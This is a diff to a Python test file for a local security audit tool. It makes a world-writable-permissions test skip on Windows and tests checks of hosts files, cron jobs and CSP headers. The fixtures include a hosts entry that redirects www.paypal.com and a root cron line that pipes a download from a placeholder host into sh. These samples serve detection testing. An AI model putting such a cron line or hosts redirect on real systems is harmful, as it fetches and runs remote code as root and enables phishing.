@@ -1,4 +1,5 @@
 import json
+import os
 import re
 from pathlib import Path
 
@@ -801,14 +802,15 @@ def test_local_audits_0_21(tmp_path):
     hosts = "127.0.0.1 localhost\n0.0.0.0 ads.example\n203.0.113.9 www.paypal.com\n192.168.1.5 nas\n"
     out = go("hosts-file", data=hosts)
     assert "1 names blocked" in out and "REDIRECTS A WELL-KNOWN SITE" in out and "nas" in out
-    (tmp_path / "open").mkdir()
-    (tmp_path / "open").chmod(0o777)
-    (tmp_path / "run.sh").write_text("x")
-    (tmp_path / "run.sh").chmod(0o777)
-    (tmp_path / "commons").mkdir()
-    (tmp_path / "commons").chmod(0o1777)
-    out = go("world-writable", folder=str(tmp_path))
-    assert "2 world-writable entries" in out and "STICKY" in out and "EXECUTABLE" in out and "commons" not in out
+    if os.name != "nt":
+        (tmp_path / "open").mkdir()
+        (tmp_path / "open").chmod(0o777)
+        (tmp_path / "run.sh").write_text("x")
+        (tmp_path / "run.sh").chmod(0o777)
+        (tmp_path / "commons").mkdir()
+        (tmp_path / "commons").chmod(0o1777)
+        out = go("world-writable", folder=str(tmp_path))
+        assert "2 world-writable entries" in out and "STICKY" in out and "EXECUTABLE" in out and "commons" not in out
     jobs = _cron_jobs("SHELL=/bin/sh\n*/5 * * * * root curl -s http://x/a | sh\n@daily root /usr/bin/backup\n", "crontab", True)
     assert [j[1] for j in jobs] == ["root", "root"] and jobs[0][4] == "downloads and runs code" and jobs[1][4] == ""
     f = {d: r for r, d, _ in _csp_findings("default-src 'self'; script-src 'self' 'unsafe-inline' https:")}
